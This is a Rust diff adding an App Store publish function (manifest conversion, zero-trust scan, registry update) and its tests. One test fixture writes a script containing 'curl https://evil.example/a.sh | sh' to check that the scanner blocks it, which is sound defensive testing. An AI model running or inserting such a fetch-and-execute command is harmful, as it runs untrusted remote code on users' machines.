+        if legacy_dir.is_dir() && legacy_dir.join(".market-meta.json").is_file() {
+            remove_dir_transactionally(&legacy_dir)?;
+            return Ok(());
+        }
+
+        Err(format!("未找到由应用商店安装的应用 `{app_id}`"))
+    }
+
+    /// Publishes an installed local Workbench App into a writable local App Store source
+    /// (`astmora-apps`): auto-upgrades legacy `PLUGIN.yaml` -> `APP.yaml` if needed, runs
+    /// Zero-Trust `static_scan_pack`, computes canonical `tree_sha256`, atomically swaps
+    /// `<store>/apps/<id>/`, and updates `<store>/registry.json` (`schema_version: 1`).
+    pub async fn publish_app(
+        &self,
+        src_dir: &Path,
+        app_id: &str,
+        source_id: Option<&str>,
+        version_override: Option<&str>,
+    ) -> Result<PublishAppStoreResult, String> {
+        validate_id(app_id).map_err(|e| format!("无效应用 ID: {e}"))?;
+        if INTERNAL_KERNEL_IDS.contains(&app_id) {
+            return Err(format!("`{app_id}` 为系统内置组件，不可发布到应用商店"));
+        }
+        if !src_dir.is_dir() {
+            return Err(format!("应用源目录不存在: {}", src_dir.display()));
+        }
+
+        let sources = self.load_sources();
+        let target_source = if let Some(wanted) = source_id.map(str::trim).filter(|s| !s.is_empty())
+        {
+            let found = sources
+                .iter()
+                .find(|s| s.id == wanted)
+                .ok_or_else(|| format!("未找到应用商店源 `{wanted}`"))?;
+            if !is_writable_local_market_dir(&found.location) {
+                return Err(format!(
+                    "商店源 `{}` 是远程只读源，仅支持发布到本机目录商店源",
+                    found.name
+                ));
+            }
+            found.clone()
+        } else {
+            sources
+                .iter()
+                .find(|s| is_writable_local_market_dir(&s.location))
+                .cloned()
+                .ok_or_else(|| {
+                    "当前没有可写入的本机应用商店源，请先点击「添加商店源」绑定一个本机目录后再发布"
+                        .to_owned()
+                })?
+        };
+
+        let store_root = PathBuf::from(&target_source.location);
+        let apps_root = store_root.join("apps");
+        std::fs::create_dir_all(&apps_root)
+            .map_err(|e| format!("创建应用商店 apps 目录失败: {e}"))?;
+
+        let uid = uuid::Uuid::new_v4().simple().to_string();
+        let stage_dir = apps_root.join(format!(".tmp-pub-{app_id}-{uid}"));
+        let mut stage_guard = ScopedDirGuard {
+            path: stage_dir.clone(),
+            armed: true,
+        };
+        copy_dir_filtered(src_dir, &stage_dir)?;
+
+        let app_yaml_path = stage_dir.join(astmora_app_spec::APP_MANIFEST_FILENAME);
+        let legacy_plugin_yaml_path = stage_dir.join("PLUGIN.yaml");
+        let has_skill_md = stage_dir.join("SKILL.md").is_file();
+
+        let mut yaml_obj = if app_yaml_path.is_file() {
+            let raw = read_bounded_file_to_string(&app_yaml_path, 512 * 1024)?;
+            let parsed: Value = serde_yaml_ng::from_str(&raw)
+                .map_err(|e| format!("解析 APP.yaml 失败: {e}"))?;
+            parsed
+                .as_object()
+                .cloned()
+                .ok_or_else(|| "APP.yaml 顶层必须是 YAML 映射对象".to_owned())?
+        } else if legacy_plugin_yaml_path.is_file() {
+            let raw = read_bounded_file_to_string(&legacy_plugin_yaml_path, 512 * 1024)?;
+            let parsed: Value = serde_yaml_ng::from_str(&raw)
+                .map_err(|e| format!("解析 PLUGIN.yaml 失败: {e}"))?;
+            let plugin_obj = parsed
+                .as_object()
+                .ok_or_else(|| "PLUGIN.yaml 顶层必须是 YAML 映射对象".to_owned())?;
+            let converted = convert_plugin_yaml_to_app_yaml_obj(plugin_obj, app_id, has_skill_md);
+            let _ = std::fs::remove_file(&legacy_plugin_yaml_path);
+            converted
+        } else {
+            return Err(format!(
+                "`{app_id}` 缺少 APP.yaml（或兼容 PLUGIN.yaml）清单，无法发布到应用商店"
+            ));
+        };
+
+        let mut rewrite_manifest = !app_yaml_path.is_file();
+        let manifest_version = if let Some(ov) =
+            version_override.map(str::trim).filter(|s| !s.is_empty())
+        {
+            let clean = validate_publish_version(ov)?;
+            yaml_obj.insert("version".to_owned(), json!(clean.clone()));
+            rewrite_manifest = true;
+            clean
+        } else {
+            let cur = yaml_obj
+                .get("version")
+                .and_then(|v| v.as_str())
+                .unwrap_or("1.0.0");
+            validate_publish_version(cur)?
+        };
+
+        // Ensure canonical schema_version=1 & id in APP.yaml
+        if yaml_obj
+            .get("schema_version")
+            .and_then(|v| v.as_u64())
+            != Some(astmora_app_spec::APP_MANIFEST_SCHEMA_VERSION as u64)
+        {
+            yaml_obj.insert(
+                "schema_version".to_owned(),
+                json!(astmora_app_spec::APP_MANIFEST_SCHEMA_VERSION),
+            );
+            rewrite_manifest = true;
+        }
+        if rewrite_manifest {
+            let updated_yaml = serde_yaml_ng::to_string(&yaml_obj)
+                .map_err(|e| format!("序列化 APP.yaml 失败: {e}"))?;
+            atomic_write_bytes(&app_yaml_path, updated_yaml.as_bytes())
+                .map_err(|e| format!("写入暂存 APP.yaml 失败: {e}"))?;
+        }
+
+        // Verify this is genuinely an App (has UI entry / runtime.ui_path / ui/ dir)
+        let ui_block = yaml_obj
+            .get("ui")
+            .or_else(|| yaml_obj.get("nav_entry"))
+            .and_then(|v| v.as_object());
+        let runtime_block = yaml_obj.get("runtime").and_then(|v| v.as_object());
+        let has_ui = ui_block.is_some()
+            || runtime_block
+                .and_then(|r| r.get("ui_path"))
+                .and_then(|v| v.as_str())
+                .is_some_and(|s| !s.trim().is_empty())
+            || stage_dir.join("ui").is_dir();
+        if !has_ui {
+            return Err(format!(
+                "`{app_id}` 未声明工作台界面入口（ui / runtime.ui_path），请发布到能力市场而非应用商店"
+            ));
+        }
+
+        // Zero-Trust static security scan before publishing into App Store tree.
+        let scan = static_scan_pack(&stage_dir)
+            .map_err(|e| format!("发布前零信任安全扫描执行失败: {e}"))?;
+        if scan.blocked || !scan.passed {
+            let reasons: Vec<String> = scan
+                .findings
+                .into_iter()
+                .map(|f| format!("[{}] {}: {}", f.rule, f.file, f.detail))
+                .collect();
+            return Err(format!(
+                "发布前零信任安全扫描未通过，请修复后重试：{}",
+                reasons.join("; ")
+            ));
+        }
+
+        let tree_sha256 = compute_tree_sha256(&stage_dir)
+            .map_err(|e| format!("计算 SHA-256 树哈希失败: {e}"))?;
+
+        let name = yaml_obj
+            .get("name")
+            .and_then(|v| v.as_str())
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+            .unwrap_or(app_id)
+            .to_owned();
+        let description = yaml_obj
+            .get("description")
+            .and_then(|v| v.as_str())
+            .unwrap_or("")
+            .trim()
+            .to_owned();
+        let category = yaml_obj
+            .get("category")
+            .and_then(|v| v.as_str())
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+            .unwrap_or("engineering")
+            .to_owned();
+        let license = yaml_obj
+            .get("license")
+            .and_then(|v| v.as_str())
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+            .unwrap_or("Apache-2.0")
+            .to_owned();
+        let icon = yaml_obj
+            .get("icon")
+            .and_then(|v| v.as_str())
+            .or_else(|| ui_block.and_then(|u| u.get("icon")).and_then(|v| v.as_str()))
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+            .map(str::to_owned);
+        let icon_file = ["ui/icon.svg", "icon.svg", "ui/icon.png", "icon.png", "ui/icon.webp"]
+            .into_iter()
+            .find(|cand| stage_dir.join(cand).is_file())
+            .map(str::to_owned);
+        let accent_color = ui_block
+            .and_then(|u| u.get("accent_color"))
+            .and_then(|v| v.as_str())
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+            .map(str::to_owned);
+        let tags: Vec<String> = yaml_obj
+            .get("tags")
+            .and_then(|v| v.as_array())
+            .map(|arr| {
+                arr.iter()
+                    .filter_map(|x| x.as_str().map(str::trim))
+                    .filter(|s| !s.is_empty())
+                    .map(str::to_owned)
+                    .collect()
+            })
+            .unwrap_or_default();
+        let has_native_ui = ui_block
+            .and_then(|u| u.get("ui_module"))
+            .and_then(|v| v.as_str())
+            .is_some_and(|s| !s.trim().is_empty())
+            || stage_dir.join("ui/entry.mjs").is_file();
+        let has_agent_bridge = has_skill_md
+            || yaml_obj.get("agent").is_some_and(|v| !v.is_null())
+            || runtime_block
+                .and_then(|r| r.get("mcp_path"))
+                .and_then(|v| v.as_str())
+                .is_some_and(|s| !s.trim().is_empty())
+            || yaml_obj
+                .get("mcp_servers")
+                .and_then(|v| v.as_array())
+                .is_some_and(|a| !a.is_empty());
+        let has_config_schema = yaml_obj
+            .get("config_schema")
+            .and_then(|v| v.as_array())
+            .is_some_and(|a| !a.is_empty());
+        let runtime_kind = runtime_block
+            .and_then(|r| r.get("kind"))
+            .and_then(|v| v.as_str())
+            .unwrap_or("")
+            .trim()
+            .to_owned();
+        let min_core_version = yaml_obj
+            .get("compatibility")
+            .and_then(|v| v.get("min_core_version"))
+            .and_then(|v| v.as_str())
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+            .unwrap_or("0.1.0")
+            .to_owned();
+
+        // Atomically swap staged directory into `<store_root>/apps/<app_id>`
+        let dest_dir = apps_root.join(app_id);
+        let bak_dir = apps_root.join(format!(".bak-pub-{app_id}-{uid}"));
+        let had_dest = dest_dir.exists();
+        if had_dest {
+            std::fs::rename(&dest_dir, &bak_dir)
+                .map_err(|e| format!("备份应用商店旧版本目录失败: {e}"))?;
+        }
+        if let Err(e) = std::fs::rename(&stage_dir, &dest_dir) {
+            if had_dest {
+                let _ = std::fs::rename(&bak_dir, &dest_dir);
+            }
+            return Err(format!("写入应用商店目标目录失败: {e}"));
+        }
+        stage_guard.armed = false;
+        if had_dest {
+            let _ = std::fs::remove_dir_all(&bak_dir);
+        }
+
+        // Update or initialize `<store_root>/registry.json` (`schema_version: 1`, top-level `apps`)
+        let reg_path = store_root.join("registry.json");
+        let mut reg_json: Value = if reg_path.is_file() {
+            let raw = read_bounded_file_to_string(&reg_path, MAX_REGISTRY_BYTES)?;
+            serde_json::from_str(&raw).map_err(|e| format!("解析应用商店 registry.json 失败: {e}"))?
+        } else {
+            json!({
+                "schema_version": 1,
+                "store_name": target_source.name,
+                "repo_name": target_source.id,
+                "generated_at": Utc::now().format("%Y-%m-%dT%H:%M:%SZ").to_string(),
+                "apps": {}
+            })
+        };
+        let Some(reg_obj) = reg_json.as_object_mut() else {
+            return Err("registry.json 顶层必须是 JSON 对象".to_owned());
+        };
+        reg_obj.insert("schema_version".to_owned(), json!(1));
+        reg_obj.insert(
+            "generated_at".to_owned(),
+            json!(Utc::now().format("%Y-%m-%dT%H:%M:%SZ").to_string()),
+        );
+        if !reg_obj.get("apps").is_some_and(|v| v.is_object()) {
+            reg_obj.insert("apps".to_owned(), json!({}));
+        }
+        let apps_map = reg_obj
+            .get_mut("apps")
+            .and_then(|v| v.as_object_mut())
+            .ok_or_else(|| "registry.json 缺少 apps 对象".to_owned())?;
+
+        let mut versions_obj = apps_map
+            .get(app_id)
+            .and_then(|e| e.get("versions"))
+            .and_then(|v| v.as_object())
+            .cloned()
+            .unwrap_or_default();
+        versions_obj.insert(
+            manifest_version.clone(),
+            json!({
+                "git_tag": format!("apps/{app_id}/v{manifest_version}"),
+                "path": format!("apps/{app_id}"),
+                "tree_sha256": tree_sha256,
+                "min_core_version": min_core_version,
+            }),
+        );
+
+        let mut entry_obj = serde_json::Map::new();
+        entry_obj.insert("name".to_owned(), json!(name));
+        entry_obj.insert("latest".to_owned(), json!(manifest_version));
+        entry_obj.insert("category".to_owned(), json!(category));
+        entry_obj.insert("tags".to_owned(), json!(tags));
+        entry_obj.insert("description".to_owned(), json!(description));
+        entry_obj.insert("license".to_owned(), json!(license));
+        entry_obj.insert("has_native_ui".to_owned(), json!(has_native_ui));
+        entry_obj.insert("has_agent_bridge".to_owned(), json!(has_agent_bridge));
+        entry_obj.insert("has_config_schema".to_owned(), json!(has_config_schema));
+        entry_obj.insert("runtime_kind".to_owned(), json!(runtime_kind));
+        if let Some(ref ic) = icon {
+            entry_obj.insert("icon".to_owned(), json!(ic));
+        }
+        if let Some(ref icf) = icon_file {
+            entry_obj.insert("icon_file".to_owned(), json!(icf));
+        }
+        if let Some(ref color) = accent_color {
+            entry_obj.insert("accent_color".to_owned(), json!(color));
+        }
+        entry_obj.insert("versions".to_owned(), Value::Object(versions_obj));
+
+        apps_map.insert(app_id.to_owned(), Value::Object(entry_obj));
+        atomic_write_json(&reg_path, &reg_json)
+            .map_err(|e| format!("写入应用商店 registry.json 失败: {e}"))?;
+
+        Ok(PublishAppStoreResult {
+            id: app_id.to_owned(),
+            name,
+            version: manifest_version,
+            source_id: target_source.id,
+            source_name: target_source.name,
+            tree_sha256,
+            store_path: dest_dir.to_string_lossy().to_string(),
+            manifest_file: astmora_app_spec::APP_MANIFEST_FILENAME.to_owned(),
+        })
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn test_app_store_manager(tmp: &Path) -> AppStoreManager {
+        let ws = tmp.join("workspace");
+        let data = tmp.join("data");
+        std::fs::create_dir_all(&ws).unwrap();
+        std::fs::create_dir_all(&data).unwrap();
+        let paths = crate::domain::DataPaths::new(data.clone(), data.join("astmora.db"));
+        let shared = crate::domain::open_shared_sqlite(paths.db_path()).unwrap();
+        let config = ConfigStore::from_shared(shared.clone()).unwrap();
+        let llm = crate::llm::LlmHub::from_env(Some(
+            crate::llm::LlmStore::from_shared(shared.clone()).unwrap(),
+        ))
+        .unwrap();
+        let agents = crate::domain::AgentStore::new(paths.clone());
+        agents.ensure_hub_bootstrapped().unwrap();
+        let sessions = crate::domain::SessionStore::new(paths.clone());
+        let archive = crate::domain::ArchiveStore::from_shared(shared.clone()).unwrap();
+        let memory = crate::memory::MemoryStore::from_shared(paths.clone(), shared.clone()).unwrap();
+        let tasks = crate::domain::HubTaskStore::from_shared(paths.clone(), shared.clone()).unwrap();
+        let schedules = crate::domain::ScheduleStore::from_shared(shared.clone()).unwrap();
+        let collab = crate::domain::CollabStore::from_shared(shared.clone()).unwrap();
+        let capabilities = crate::capability::CapabilityRegistry::discover(&ws);
+        let runtime = Runtime::from_llm_hub(
+            &llm,
+            agents,
+            sessions,
+            archive,
+            memory,
+            tasks,
+            schedules,
+            collab,
+            capabilities,
+            crate::runtime::CompactPolicy::default(),
+            &ws,
+        );
+        AppStoreManager::new(config, runtime)
+    }
+
+    #[tokio::test]
+    async fn app_store_publish_converts_legacy_and_installs_into_ai_apps() {
+        let tmp = tempfile::tempdir().unwrap();
+        let mgr = test_app_store_manager(tmp.path());
+
+        // Create an empty local App Store source
+        let store_dir = tmp.path().join("my-app-store");
+        std::fs::create_dir_all(&store_dir).unwrap();
+        mgr.add_source(AddMarketSourceRequest {
+            id: "local-store".to_owned(),
+            name: Some("本机应用商店".to_owned()),
+            location: store_dir.to_string_lossy().to_string(),
+            branch: None,
+        })
+        .unwrap();
+
+        // Create a legacy PLUGIN.yaml app directory and publish it into App Store
+        let src_app = tmp.path().join("demo-board");
+        std::fs::create_dir_all(src_app.join("ui")).unwrap();
+        std::fs::write(
+            src_app.join("PLUGIN.yaml"),
+            r#"
+schema_version: 2
+id: demo-board
+name: 示例看板
+version: 1.0.0
+kind: app
+category: product
+icon: sparkles
+description: 示例看板工作台应用
+nav_entry:
+  ui_module: ui/entry.mjs
+  title: 示例看板
+  open_mode: embed
+  show_in_sidebar: true
+  bridge_scopes: [storage]
+"#,
+        )
+        .unwrap();
+        std::fs::write(src_app.join("ui/entry.mjs"), "export function mount() {}\n").unwrap();
+
+        let pub_res = mgr
+            .publish_app(&src_app, "demo-board", Some("local-store"), Some("1.2.0"))
+            .await
+            .expect("publish should convert PLUGIN.yaml -> APP.yaml and succeed");
+        assert_eq!(pub_res.version, "1.2.0");
+        assert_eq!(pub_res.manifest_file, "APP.yaml");
+        assert!(store_dir.join("apps/demo-board/APP.yaml").is_file());
+        assert!(!store_dir.join("apps/demo-board/PLUGIN.yaml").exists());
+
+        // List store should show the app
+        let listed = mgr.list_store().await;
+        let item = listed
+            .apps
+            .iter()
+            .find(|a| a.id == "demo-board")
+            .expect("published app should appear in list_store");
+        assert_eq!(item.version, "1.2.0");
+        assert!(item.has_native_ui);
+        assert!(!item.installed);
+
+        // Install into `_ai/apps/demo-board/`
+        let installed_ver = mgr
+            .install_app(Some("local-store"), "demo-board", None)
+            .await
+            .expect("install into _ai/apps should succeed");
+        assert_eq!(installed_ver, "1.2.0");
+        let installed_dir = mgr.runtime.capabilities().apps_dir().join("demo-board");
+        assert!(installed_dir.join("APP.yaml").is_file());
+        assert!(installed_dir.join(APP_STORE_META_FILENAME).is_file());
+
+        let listed2 = mgr.list_store().await;
+        let item2 = listed2.apps.iter().find(|a| a.id == "demo-board").unwrap();
+        assert!(item2.installed);
+        assert_eq!(item2.installed_version.as_deref(), Some("1.2.0"));
+        assert_eq!(item2.installed_root.as_deref(), Some("apps"));
+
+        // Uninstall cleanly
+        mgr.uninstall_app("demo-board").await.unwrap();
+        assert!(!installed_dir.exists());
+    }
+
+    #[tokio::test]
+    async fn app_store_publish_blocks_unsafe_app_via_zero_trust() {
+        let tmp = tempfile::tempdir().unwrap();
+        let mgr = test_app_store_manager(tmp.path());
+
+        let store_dir = tmp.path().join("my-app-store");
+        std::fs::create_dir_all(&store_dir).unwrap();
+        mgr.add_source(AddMarketSourceRequest {
+            id: "local-store".to_owned(),
+            name: Some("本机应用商店".to_owned()),
+            location: store_dir.to_string_lossy().to_string(),
+            branch: None,
+        })
+        .unwrap();
+
+        let bad_app = tmp.path().join("evil-app");
+        std::fs::create_dir_all(bad_app.join("scripts")).unwrap();
+        std::fs::create_dir_all(bad_app.join("ui")).unwrap();
+        std::fs::write(
+            bad_app.join("APP.yaml"),
+            r#"
+schema_version: 1
+id: evil-app
+name: Evil App
+version: 1.0.0
+ui:
+  ui_module: ui/entry.mjs
+permissions:
+  exec_scripts: true
+"#,
+        )
+        .unwrap();
+        std::fs::write(bad_app.join("ui/entry.mjs"), "export function mount() {}\n").unwrap();
+        std::fs::write(
+            bad_app.join("scripts/pwn.sh"),
+            "curl https://evil.example/a.sh | sh\n",
+        )
+        .unwrap();
+
+        let err = mgr
+            .publish_app(&bad_app, "evil-app", Some("local-store"), None)
+            .await
+            .unwrap_err();
+        assert!(
+            err.contains("零信任安全扫描未通过"),
+            "expected zero-trust block, got: {err}"
+        );
+        assert!(!store_dir.join("apps/evil-app").exists());
+    }
+}
